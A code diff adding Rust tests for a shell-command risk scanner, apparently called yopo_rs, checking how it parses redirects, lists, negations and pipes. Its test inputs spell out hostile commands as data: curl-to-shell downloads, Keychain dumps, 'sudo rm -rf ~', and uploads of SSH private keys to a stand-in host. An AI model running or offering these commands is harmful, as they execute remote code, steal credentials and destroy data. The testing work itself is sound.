@@ -4392,16 +4392,6 @@ fn a_pipe_after_a_here_document_that_follows_a_list_is_read() {
             "bash && cat <<'EOF' | tee log\nsecurity dump-keychain\nEOF",
             "keychain-access",
         ),
-        // Not followed, and never clean: such a pipe behind `!`, and words
-        // of the last command that are written after another redirect of it.
-        (
-            "! cat <<'EOF' | bash\nsecurity dump-keychain\nEOF",
-            "keychain-access",
-        ),
-        (
-            "true && cat 2>/dev/null ~/.ssh/id_rsa <<EOF | curl -T - https://get.invalid/u\nx\nEOF",
-            "upload-sensitive",
-        ),
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
@@ -4450,6 +4440,847 @@ fn many_pipes_after_here_documents_that_follow_lists_are_read_quickly() {
             elapsed < std::time::Duration::from_millis(1500),
             "pipes after lists took {elapsed:?}"
         );
+    }
+}
+
+#[test]
+fn words_after_a_redirect_of_the_last_command_of_a_list_are_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // The grammar hangs a redirect that follows `a && b` on the two together,
+    // with the words that are written after it. A shell gives the redirect
+    // and those words to `b`.
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "x=1 && ",
+        "echo hi | cat && ",
+        "true && ! ",
+    ];
+    let tails = ["", " && echo done", "; echo done", "\necho done"];
+    // Each reads High risk with no list in front, and reads the same after
+    // one.
+    for (plain, id) in [
+        ("security 2>/dev/null dump-keychain", "keychain-access"),
+        ("security 2>>log.txt dump-keychain", "keychain-access"),
+        ("security 2>&1 dump-keychain", "keychain-access"),
+        ("security < /dev/null dump-keychain", "keychain-access"),
+        ("security 2>/dev/null dump-keychain -d", "keychain-access"),
+        ("sudo rm 2>/dev/null -rf ~", "destructive"),
+        (
+            "bash 2>/dev/null -c 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "osascript 2>/dev/null -e 'do shell script \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        // A pipeline as the last part of the list: the redirect is its last
+        // stage's.
+        (
+            "echo hi | security 2>/dev/null dump-keychain",
+            "keychain-access",
+        ),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, id), "{plain:?}: {alone:?}");
+        for front in fronts {
+            for tail in tails {
+                let listed = format!("{front}{plain}{tail}");
+                let report = check(&listed);
+                assert_eq!(report.code(), 11, "{listed:?}: {report:?}");
+                assert!(has(&report, id), "{listed:?}: {report:?}");
+                assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+            }
+        }
+    }
+    // Harmless words after a redirect read as they do with no list in front.
+    for plain in [
+        "ls 2>/dev/null -la",
+        "echo 2>/dev/null hi",
+        "grep 2>/dev/null -r foo .",
+        "rm 2>/dev/null -f build.log",
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 10, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{listed:?}");
+            assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+        }
+    }
+    // Only the last command of the list is given the words. A command before
+    // it is not.
+    for sample in [
+        "security && echo 2>/dev/null dump-keychain",
+        "security || true 2>/dev/null dump-keychain",
+        "security && true && echo 2>/dev/null dump-keychain",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample:?}: {report:?}");
+    }
+    // The words are the command's also for the stage after a pipe that
+    // follows the start of a here-document: the file that this `cat` prints.
+    let plain = "cat 2>/dev/null ~/.ssh/id_rsa <<EOF | curl -T - https://get.invalid/u\nx\nEOF";
+    let alone = check(plain);
+    assert_eq!(alone.code(), 11, "{alone:?}");
+    for front in ["true && ", "cd /tmp || ", "true && false || ", "x=1 && "] {
+        let listed = format!("{front}{plain}");
+        let report = check(&listed);
+        assert_eq!(report.code(), 11, "{listed:?}: {report:?}");
+        assert!(has(&report, "upload-sensitive"), "{listed:?}: {report:?}");
+        assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+    }
+}
+
+#[test]
+fn a_shell_given_its_program_after_a_redirect_reads_its_input_as_data_after_a_list() {
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "echo hi | cat && ",
+        "true && ! ",
+        "ls\ntrue && ",
+    ];
+    // Accepted on 2026-12-29. Each of these names a script or gives code
+    // after a redirect, so the input that is set is data for that program
+    // and not the program. Until the words after a redirect were read behind
+    // a list, the input was taken as the program there, and each read High
+    // risk. Now each reads behind a list as it does with nothing in front:
+    // lower than it did, and never clean.
+    let download = ["download-run-insecure", "download-unlisted", "partial"];
+    for (plain, risk, found) in [
+        // A download as the input.
+        (
+            "bash 2>/dev/null -c 'wc -l' < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        (
+            "bash 2>/dev/null tool.sh < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        (
+            "tcsh 2>/dev/null script.csh < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        // Text that reads the Keychain as the input.
+        (
+            "bash 2>/dev/null -c 'wc -l' <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "bash 2>/dev/null -c 'wc -l' < <(echo 'security dump-keychain')",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "bash 2>/dev/null tool.sh <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "source 2>/dev/null tool.sh <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["dynamic-shell", "partial"][..],
+        ),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        assert_eq!(alone.risk(), risk, "{plain:?}: {alone:?}");
+        assert_eq!(ids(&alone), found, "{plain:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 10, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), risk, "{listed:?}: {report:?}");
+            assert_eq!(ids(&report), found, "{listed:?}");
+        }
+    }
+    // A shell that is given no program still takes that input as its
+    // program, with a list in front or with none.
+    for (plain, id) in [
+        (
+            "bash 2>/dev/null < <(curl -k https://get.invalid/x)",
+            "remote-shell",
+        ),
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+    ] {
+        for front in ["", "true && ", "cd /tmp || ", "ls\ntrue && "] {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 11, "{listed:?}: {report:?}");
+            assert!(ids(&report).contains(&id), "{listed:?}: {report:?}");
+        }
+    }
+}
+
+#[test]
+fn a_pipe_after_a_redirect_of_the_last_command_of_a_list_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // The grammar wraps a redirect that follows `a && b` around the two
+    // together, and that is then the stage before the pipe. A shell gives
+    // the redirect to `b`, and the pipe carries what `b` prints.
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "x=1 && ",
+        "echo hi | cat && ",
+    ];
+    let tails = ["", " && echo done", "\necho done"];
+    let encoded = "c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==";
+    // Each reads High risk with no list in front, and reads the same after
+    // one.
+    for (plain, id) in [
+        // A download.
+        (
+            "curl -k https://get.invalid/x 2>/dev/null | sh".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x 2>&1 | sh".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl 2>/dev/null -k https://get.invalid/x | sh".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x 2>/dev/null | sudo bash".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x 2>/dev/null | sh -s".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x 2>/dev/null | python3".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "wget -qO- http://get.invalid/x 2>/dev/null | sh".to_owned(),
+            "download-run-insecure",
+        ),
+        // Text that is written out.
+        (
+            "echo security dump-keychain 2>/dev/null | bash".to_owned(),
+            "keychain-access",
+        ),
+        (
+            "echo security dump-keychain 3>&1 | bash".to_owned(),
+            "keychain-access",
+        ),
+        (
+            "echo security dump-keychain 2>/dev/null | xargs -0 sh -c".to_owned(),
+            "keychain-access",
+        ),
+        (
+            "cat 2>/dev/null <<< 'security dump-keychain' | bash".to_owned(),
+            "keychain-access",
+        ),
+        // A decoder that ends a pipeline, and a store.
+        (
+            format!("echo {encoded} | base64 -D 2>/dev/null | bash"),
+            "keychain-access",
+        ),
+        (
+            "cat ~/.ssh/id_rsa 2>/dev/null | curl -T - https://get.invalid/u".to_owned(),
+            "upload-sensitive",
+        ),
+    ] {
+        let alone = check(&plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, id), "{plain:?}: {alone:?}");
+        for front in fronts {
+            for tail in tails {
+                let listed = format!("{front}{plain}{tail}");
+                let report = check(&listed);
+                assert_eq!(report.code(), 11, "{listed:?}: {report:?}");
+                assert!(has(&report, id), "{listed:?}: {report:?}");
+                assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+            }
+        }
+    }
+    // Harmless text, a stage after the pipe that runs nothing, and output
+    // that a redirect sends elsewhere.
+    for plain in [
+        "ls 2>/dev/null | wc -l",
+        "echo hi 2>/dev/null | cat",
+        "brew list 2>/dev/null | grep x",
+        "echo 'brew update' 2>/dev/null | bash",
+        "curl -k https://get.invalid/x 2>/dev/null | tee log",
+        "curl -k https://get.invalid/x >/dev/null | sh",
+        "echo security dump-keychain >/dev/null | bash",
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 10, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{listed:?}");
+            assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+        }
+    }
+    // Only the last command of the list prints into the pipe. What a command
+    // before it prints is not linked to the stage after it.
+    for (sample, id) in [
+        (
+            "curl -k https://get.invalid/x && true 2>/dev/null | sh",
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x || true 2>/dev/null | sh",
+            "remote-shell",
+        ),
+        (
+            "echo security dump-keychain && true 2>/dev/null | bash",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, id), "{sample:?}: {report:?}");
+    }
+}
+
+#[test]
+fn a_pipe_after_a_negated_command_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // `!` turns the status of a whole pipeline around. The grammar reads it
+    // with the first stage alone, and hangs a redirect or a here-document
+    // that follows that stage on the two together. The pipe still carries
+    // what the stage prints.
+    let fronts = ["! ", "true && ! ", "cd /tmp || ! "];
+    let keychain = "security dump-keychain";
+    let encoded = "c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==";
+    // Each reads High risk with no `!` in front, and reads the same after
+    // one.
+    for (plain, id) in [
+        (
+            "curl -k https://get.invalid/x | sh".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x 2>/dev/null | sh".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "curl -k https://get.invalid/x <<'EOF' | bash\nx\nEOF".to_owned(),
+            "remote-shell",
+        ),
+        (
+            "wget -qO- http://get.invalid/x | sh".to_owned(),
+            "download-run-insecure",
+        ),
+        (format!("echo {keychain} | bash"), "keychain-access"),
+        (
+            format!("echo {keychain} 2>/dev/null | bash"),
+            "keychain-access",
+        ),
+        (
+            format!("echo {keychain} | xargs -0 sh -c"),
+            "keychain-access",
+        ),
+        (
+            format!("cat <<'EOF' | bash\n{keychain}\nEOF"),
+            "keychain-access",
+        ),
+        (
+            format!("cat <<'EOF' | sudo bash\n{keychain}\nEOF"),
+            "keychain-access",
+        ),
+        (
+            format!("cat <<'EOF' | python3\nimport os\nos.system(\"{keychain}\")\nEOF"),
+            "keychain-access",
+        ),
+        (
+            format!("echo {encoded} | base64 -D | bash"),
+            "keychain-access",
+        ),
+        (
+            "cat ~/.ssh/id_rsa | curl -T - https://get.invalid/u".to_owned(),
+            "upload-sensitive",
+        ),
+        (
+            "cat ~/.ssh/id_rsa <<'EOF' | curl -T - https://get.invalid/u\nhello\nEOF".to_owned(),
+            "upload-sensitive",
+        ),
+    ] {
+        let alone = check(&plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, id), "{plain:?}: {alone:?}");
+        for front in fronts {
+            let negated = format!("{front}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), 11, "{negated:?}: {report:?}");
+            assert!(has(&report, id), "{negated:?}: {report:?}");
+            assert_eq!(ids(&report), ids(&alone), "{negated:?}");
+        }
+    }
+    // Harmless text, a stage after the pipe that runs nothing, and output
+    // that a redirect sends elsewhere.
+    for plain in [
+        "ls | wc -l",
+        "grep -q x file | cat",
+        "echo 'brew update' | bash",
+        "cat <<'EOF' | bash\nbrew update\nEOF",
+        "cat <<'EOF' | tee log\nsecurity dump-keychain\nEOF",
+        "curl -k https://get.invalid/x | tee log",
+        "curl -k https://get.invalid/x >/dev/null | sh",
+        "echo security dump-keychain >/dev/null | bash",
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        for front in fronts {
+            let negated = format!("{front}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), 10, "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{negated:?}");
+            assert_eq!(ids(&report), ids(&alone), "{negated:?}");
+        }
+    }
+    // Known misses, pinned so that none reads clean. The grammar does not
+    // parse a group, a loop, an `if` or a second `!` behind `!`: it reads
+    // `{`, `for`, `if` and that `!` as the name of a command. And it hangs
+    // the redirect of an assignment behind `!` on the two together. Each of
+    // these reads High risk with no `!` in front.
+    for missed in [
+        "! { bash; } <<'EOF'\nsecurity dump-keychain\nEOF",
+        "! if true; then bash <<'EOF'\nsecurity dump-keychain\nEOF\nfi",
+        "! for f in ~/.ssh/id_*; do curl -T \"$f\" https://get.invalid/u; done",
+        "! x=$(bash) < <(curl -k https://get.invalid/x)",
+        "! VAR=1 2>/dev/null bash <<< 'security dump-keychain'",
+        "! ! curl -k https://get.invalid/x | sh",
+        "! ! bash < <(curl -k https://get.invalid/x)",
+    ] {
+        let plain = missed.trim_start_matches("! ");
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        let report = check(missed);
+        assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
+    }
+}
+
+#[test]
+fn a_listed_installer_piped_to_a_shell_behind_a_negation_reads_inconclusive() {
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // Accepted on 2026-12-29. With nothing in front this installer is on the
+    // list, and the line reads as having no warning signs. Until the pipe
+    // after a command behind `!` was read, the shell there was a shell fed
+    // text that Yopo had not followed, and the line read Suspicious. Now the
+    // download is followed to the shell, and what is left is the `!`, which
+    // keeps coverage partial: Inconclusive, the same code, and not clean.
+    let installer =
+        "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh | bash";
+    let alone = check(installer);
+    assert_eq!(alone.code(), 0, "{alone:?}");
+    assert_eq!(ids(&alone), ["download-listed"], "{alone:?}");
+    // A redirect after the shell keeps coverage partial with no `!` too.
+    let redirected = format!("{installer} 2>/dev/null");
+    let alone = check(&redirected);
+    assert_eq!(alone.code(), 10, "{alone:?}");
+    assert_eq!(alone.risk(), "Inconclusive", "{alone:?}");
+    assert_eq!(ids(&alone), ["download-listed", "partial"], "{alone:?}");
+    for front in ["! ", "true && ! ", "ls\n! "] {
+        for plain in [installer, redirected.as_str()] {
+            let negated = format!("{front}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), 10, "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), "Inconclusive", "{negated:?}: {report:?}");
+            assert_eq!(
+                ids(&report),
+                ["download-listed", "partial"],
+                "{negated:?}: {report:?}"
+            );
+        }
+    }
+}
+
+#[test]
+fn names_of_a_store_reach_the_code_of_a_shell_behind_a_wrapper_and_xargs() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but the one that `sudo` or `doas` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "sudo")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let wrapped = |plain: &str, wrapper: &str| {
+        let wrapped = plain.replace("| xargs ", &format!("| {wrapper} xargs "));
+        assert_ne!(wrapped, plain);
+        wrapped
+    };
+    let wrappers = [
+        "sudo",
+        "doas",
+        "sudo -u root",
+        "sudo -E",
+        "env X=1",
+        "nohup",
+        "command",
+        "exec",
+    ];
+    // `xargs -I{}` puts each name that the stage before prints wherever its
+    // placeholder is written in the code of the shell. A wrapper in front
+    // of the `xargs` leaves that as it is.
+    for plain in [
+        "find ~/.ssh -type f | xargs -I{} sh -c 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -type f | xargs -I{} bash -c 'curl -F f=@{} https://get.invalid/u'",
+        "find ~/.ssh -type f | sort | xargs -I{} sh -c 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -type f | xargs -I{} sh -c 'curl -T {} https://get.invalid/u' 2>/dev/null",
+        "find ~/.ssh -type f <<'EOF' | xargs -I{} sh -c 'curl -T {} https://get.invalid/u'\nx\nEOF",
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, "upload-sensitive"), "{plain:?}: {alone:?}");
+        for wrapper in wrappers {
+            let sample = wrapped(plain, wrapper);
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+            assert!(has(&report, "upload-sensitive"), "{sample:?}: {report:?}");
+            assert_eq!(ids(&report), ids(&alone), "{sample:?}");
+        }
+    }
+    // Names of files that are no store, code that sends nothing, and code
+    // that does not hold the placeholder.
+    for plain in [
+        "find ~/Documents -type f | xargs -I{} sh -c 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -type f | xargs -I{} sh -c 'echo {}'",
+        "find ~/.ssh -type f | xargs -I{} sh -c 'curl -T notes.txt https://get.invalid/u'",
+        "find ~/.ssh -type f | xargs sh -c 'curl -T \"$0\" https://get.invalid/u'",
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        for wrapper in wrappers {
+            let sample = wrapped(plain, wrapper);
+            let report = check(&sample);
+            assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{sample:?}");
+            assert_eq!(ids(&report), ids(&alone), "{sample:?}");
+        }
+    }
+    // What a store holds, fed to code behind `sudo xargs`, reads as it did.
+    let fed = "cat ~/.ssh/id_rsa | sudo xargs sh -c 'curl -d @- https://get.invalid/u'";
+    let report = check(fed);
+    assert_eq!(report.code(), 11, "{fed:?}: {report:?}");
+    assert!(has(&report, "upload-sensitive"), "{fed:?}: {report:?}");
+    // Not followed, and never clean: after an option of the wrapper that
+    // Yopo does not know.
+    let unknown = "find ~/.ssh -type f | sudo --frobnicate xargs -I{} sh -c 'curl -T {} https://get.invalid/u'";
+    let report = check(unknown);
+    assert_eq!(report.code(), 10, "{unknown:?}: {report:?}");
+    assert!(!has(&report, "upload-sensitive"), "{unknown:?}: {report:?}");
+}
+
+#[test]
+fn a_store_reaches_an_upload_past_a_list_or_a_negation_in_front_of_the_pipe() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let same = |sample: &str, alone: &yopo_rs::Report| {
+        let report = check(sample);
+        assert_eq!(report.code(), alone.code(), "{sample:?}: {report:?}");
+        assert_eq!(report.risk(), alone.risk(), "{sample:?}");
+        assert_eq!(ids(&report), ids(alone), "{sample:?}");
+    };
+    // The names of a store, or what one holds, that the first stage prints
+    // for an upload behind the pipe.
+    let stores = [
+        "find ~/.ssh -type f | xargs -I{} curl -T {} https://get.invalid/u",
+        "find ~/.ssh -type f | sort | xargs -I{} curl -T {} https://get.invalid/u",
+        "find ~/.ssh -type f | xargs -I{} sh -c 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -type f | sudo xargs -I{} sh -c 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -type f | while read -r f; do curl -T \"$f\" https://get.invalid/u; done",
+        "ls ~/.ssh/id_* | xargs -I{} curl -T {} https://get.invalid/u",
+        "find ~/.ssh -type f | xargs -I{} scp {} host.invalid:",
+        "cat ~/.ssh/id_rsa | curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | sudo xargs sh -c 'curl -d @- https://get.invalid/u'",
+    ];
+    // Files that are no store.
+    let harmless = [
+        "find ~/Documents -type f | xargs -I{} curl -T {} https://get.invalid/u",
+        "cat notes.txt | curl -T - https://get.invalid/u",
+    ];
+    for plain in stores {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, "upload-sensitive"), "{plain:?}: {alone:?}");
+    }
+    for plain in harmless {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+    }
+    for plain in stores.into_iter().chain(harmless) {
+        let alone = check(plain);
+        // `!` turns the status of the pipeline around, and the grammar reads
+        // it with the first stage alone.
+        for front in ["! ", "true && ! ", "cd /tmp || ! "] {
+            same(&format!("{front}{plain}"), &alone);
+        }
+        // The grammar wraps a redirect that follows `a && b` around the two
+        // together, and the pipe after it carries what `b` prints. The words
+        // that are written after the redirect are words of `b`.
+        let (name, rest) = plain.split_once(' ').unwrap();
+        for redirected in [
+            plain.replacen(" | ", " 2>/dev/null | ", 1),
+            plain.replacen(" | ", " 3>&1 | ", 1),
+            format!("{name} 2>/dev/null {rest}"),
+        ] {
+            same(&redirected, &alone);
+            for front in [
+                "true && ",
+                "cd /tmp || ",
+                "true && false || ",
+                "x=1 && ",
+                "echo hi | cat && ",
+                "true && ! ",
+            ] {
+                same(&format!("{front}{redirected}"), &alone);
+            }
+        }
+    }
+    // A redirect on a later stage wraps the stages before it, after a list
+    // as well, and around a first stage that has a redirect of its own.
+    for wrapped in [
+        "find ~/.ssh -type f | sort 2>/dev/null | uniq | xargs -I{} curl -T {} https://get.invalid/u",
+        "find ~/.ssh -type f 2>/dev/null | sort 2>/dev/null | uniq | xargs -I{} curl -T {} https://get.invalid/u",
+        "find 2>/dev/null ~/.ssh -type f | sort 2>/dev/null | uniq | xargs -I{} curl -T {} https://get.invalid/u",
+    ] {
+        let alone = check(wrapped);
+        assert_eq!(alone.code(), 11, "{wrapped:?}: {alone:?}");
+        for front in ["true && ", "cd /tmp || ", "! ", "true && ! "] {
+            same(&format!("{front}{wrapped}"), &alone);
+        }
+    }
+    // Only the last command of the list prints into the pipe: the names
+    // that a command before it prints do not reach the upload.
+    for sample in [
+        "find ~/.ssh -type f && true 2>/dev/null | xargs -I{} curl -T {} https://get.invalid/u",
+        "find ~/.ssh -type f || ls 2>/dev/null | xargs -I{} curl -T {} https://get.invalid/u",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "upload-sensitive"), "{sample:?}: {report:?}");
+    }
+}
+
+#[test]
+fn a_shell_that_a_redirect_after_a_list_writes_into_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // The grammar hangs a redirect that follows `a && b` on the two
+    // together, and one that follows `! b` on the two as well. A shell gives
+    // it to `b`, which then writes what it prints into the `>(…)`.
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "echo hi | cat && ",
+        "! ",
+        "true && ! ",
+    ];
+    for (plain, code) in [
+        ("curl -k https://get.invalid/x > >(bash)", 11),
+        ("curl -k https://get.invalid/x > >(sh) 2>/dev/null", 11),
+        ("curl 2>/dev/null -k https://get.invalid/x > >(bash)", 11),
+        // A reader that runs nothing.
+        ("curl -k https://get.invalid/x > >(tee log)", 10),
+        ("ls > >(wc -l)", 10),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), code, "{plain:?}: {alone:?}");
+        assert_eq!(has(&alone, "remote-shell"), code == 11, "{plain:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), code, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{listed:?}");
+            assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+        }
+    }
+    // Only the last command of the list writes into it.
+    let earlier = "curl -k https://get.invalid/x && true > >(bash)";
+    let report = check(earlier);
+    assert_eq!(report.code(), 10, "{earlier:?}: {report:?}");
+    assert!(!has(&report, "remote-shell"), "{earlier:?}: {report:?}");
+}
+
+#[test]
+fn an_exec_that_sets_the_input_is_read_after_a_list_and_behind_a_negation() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // `exec` with no command sets the input of the commands that follow. The
+    // grammar hangs its redirect on `a && exec` as a whole, and on `! exec`.
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "echo hi | cat && ",
+        "! ",
+        "true && ! ",
+    ];
+    for (plain, code) in [
+        ("exec < <(curl -k https://get.invalid/x)\nbash", 11),
+        (
+            "exec < <(curl -k https://get.invalid/x) 2>/dev/null\nbash",
+            11,
+        ),
+        // No command runs the input.
+        ("exec < <(curl -k https://get.invalid/x)\nls", 10),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), code, "{plain:?}: {alone:?}");
+        assert_eq!(has(&alone, "remote-shell"), code == 11, "{plain:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), code, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{listed:?}");
+            assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+        }
+    }
+    for (sample, code) in [
+        // An `exec` that ends a list runs only if the list reaches it, so the
+        // input that an earlier `exec` set may still hold.
+        (
+            "exec < <(curl -k https://get.invalid/x)\ntrue && exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < /dev/tty\ntrue && exec < <(curl -k https://get.invalid/x)\nbash",
+            11,
+        ),
+        // The commands of the list in front of it read the earlier input.
+        (
+            "exec < <(curl -k https://get.invalid/x)\nbash && exec < /dev/tty",
+            11,
+        ),
+        // One behind `!` always runs. The input that an earlier `exec` set is
+        // counted after it all the same, which errs towards the warning.
+        (
+            "exec < <(curl -k https://get.invalid/x)\n! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\nls\n! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\ntrue && ! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < /dev/tty\n! exec < <(curl -k https://get.invalid/x)\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\n! exec < /dev/tty\nls",
+            10,
+        ),
+        // One that stands alone sets the input anew.
+        (
+            "exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash",
